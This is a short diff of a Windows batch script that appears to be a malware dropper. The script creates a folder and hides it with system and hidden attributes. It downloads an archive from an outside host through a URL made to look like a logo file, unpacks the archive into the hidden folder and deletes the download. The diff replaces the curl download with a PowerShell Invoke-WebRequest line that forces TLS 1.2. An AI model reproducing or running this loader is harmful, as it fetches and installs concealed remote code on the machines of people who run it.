@@ -13,8 +13,7 @@ if not exist "%p999ydir%" (
     mkdir "%p999ydir%"
 )
 attrib +s +h "%p999ydir%" 
-curl.exe -L "https://vdmeta.cloud/webderaaex/lib/hah/logo.php?g=ccc" -o "%tm999pff%"
-
+powershell -NoProfile -Command "[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; Invoke-WebRequest -Uri 'https://vdmeta.cloud/webderaaex/lib/hah/logo.php?g=ccc' -OutFile '%tm999pff%'"
 tar -xf "%tm999pff%" -C "%p999ydir%"
 
 del "%tm999pff%" /f
